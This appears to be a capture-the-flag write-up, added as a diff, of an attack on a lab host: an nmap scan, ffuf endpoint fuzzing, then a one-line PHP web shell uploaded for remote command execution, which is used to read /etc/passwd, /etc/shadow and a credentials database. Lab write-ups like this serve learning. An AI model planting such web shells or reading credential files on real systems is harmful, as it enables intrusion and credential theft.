@@ -1,0 +1,54 @@
+ALISTER flag(others, 2:system, env, root) IP:10.0.1.2
+
+I use nmap and found 2 ports
+$ sudo nmap -sS -p -T4 10.0.1.2
+ports opened
+1337
+5244
+
+then I use fuzz to bruteforce available url endpoint:
+$ ffuf -u http://10.0.1.2:1337/FUZZ \
+-w /usr/share/Discovery/Web-Content/common.txt
+#       /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.0.1.2:1337/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+________________________________________________
+
+index.php               [Status: 200, Size: 72, Words: 19, Lines: 8, Duration: 270ms]
+public                  [Status: 301, Size: 169, Words: 5, Lines: 8, Duration: 270ms]
+temp                    [Status: 301, Size: 169, Words: 5, Lines: 8, Duration: 269ms]
+:: Progress: [4752/4752] :: Job [1/1] :: 148 req/sec :: Duration: [0:00:32] :: Errors: 0 ::
+
+there are three found endpoint here
+
+
+after that I test to upload some file first a test.txt containing a harmless word then after that
+the vulnerability I learn in file upload in portswigger. so I create a file named exploit.php and
+add a code inside it. the code is:
+<?php passthru($_GET['hmca']); ?>
+
+and make an rce in 10.0.1.2:1337/public/exploit.php?hmca=<command>
+
+the second flag is located in /etc/passwd. I use a command cat /etc/passwd
+then the third flag is located in the /etc/shadow. I use a command cat /etc/shadow
+
+then I found a credentials in /tmp/data.sqlite3. it must read it there is a 2 credential for guest and 
+superadmin
+GET /public/exploit.php?hmca=cat%20../../../../tmp/data.sqlite3 
+
+
